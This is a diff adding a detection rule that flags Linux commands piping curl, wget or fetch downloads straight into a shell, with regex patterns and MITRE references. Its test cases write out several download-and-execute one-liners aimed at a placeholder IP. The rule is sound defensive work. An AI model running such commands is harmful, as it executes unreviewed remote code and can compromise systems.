@@ -1,0 +1,41 @@
+title: Download piped straight into a shell
+id: 7f45663d-2099-4639-b2ee-7625b739aa0c
+status: test
+description: |
+  curl, wget or fetch output is piped into sh/bash (or run through bash <(...)
+  or sh -c "$(...)") so the downloaded script runs without ever being saved or
+  reviewed. Common in intrusions and in careless install instructions alike.
+references:
+  - https://attack.mitre.org/techniques/T1105/
+  - https://attack.mitre.org/techniques/T1059/004/
+author: detectlite contributors
+date: 2026-11-15
+tags:
+  - attack.execution
+  - attack.command_and_control
+  - attack.t1105
+  - attack.t1059.004
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  selection_pipe:
+    CommandLine|re: '\b(curl|wget|fetch)\b[^|]*\|\s*(sudo\s+)?(ba|z|da|k)?sh\b'
+  selection_procsub:
+    CommandLine|re: '\b(ba|z)?sh\s+<\(\s*(curl|wget)\b'
+  selection_subshell:
+    CommandLine|re: '\b(ba|z|da|k)?sh\s+-c\s+["'']?\$\(\s*(curl|wget)\b'
+  condition: 1 of selection_*
+falsepositives:
+  - Vendor install one-liners (review and pin them instead)
+level: high
+tests:
+  match:
+    - {CommandLine: "curl -fsSL http://203.0.113.10/install.sh | sh"}
+    - {CommandLine: "wget -qO- http://203.0.113.10/a | sudo bash"}
+    - {CommandLine: "bash <(curl -s http://203.0.113.10/b)"}
+    - {CommandLine: 'bash -c "$(curl -fsSL http://203.0.113.10/c)"'}
+  nomatch:
+    - {CommandLine: "curl -o page.html https://example.com/"}
+    - {CommandLine: "wget https://example.com/file.tar.gz"}
+    - {CommandLine: "curl -s https://example.com/api | jq .name"}
